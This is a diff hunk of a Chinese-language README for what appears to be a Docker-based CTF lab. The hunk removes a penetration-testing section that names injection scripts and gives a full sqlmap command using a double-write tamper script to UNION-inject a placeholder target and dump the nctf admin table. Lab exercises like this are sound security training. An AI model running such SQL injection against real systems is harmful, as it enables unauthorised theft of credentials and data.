@@ -89,25 +89,6 @@ docker compose up -d
 
 ---
 
-## 渗透测试工具
-
-```bash
-# Python 自动注入（推荐）
-python sqli_auto.py
-
-# Bash 版本
-./sqli_attack.sh
-
-# sqlmap + tamper
-sqlmap -u "http://<target>/say/so.php" \
-  --method=POST --data="soid=1" \
-  --headers="User-Agent: Xlcteam Browser" \
-  --tamper=./doublewrite.py \
-  --batch --technique=U -D nctf -T admin --dump
-```
-
----
-
 ## 技术栈
 
 - **服务端**: Ubuntu 22.04 + Apache 2.4 + PHP 5.6
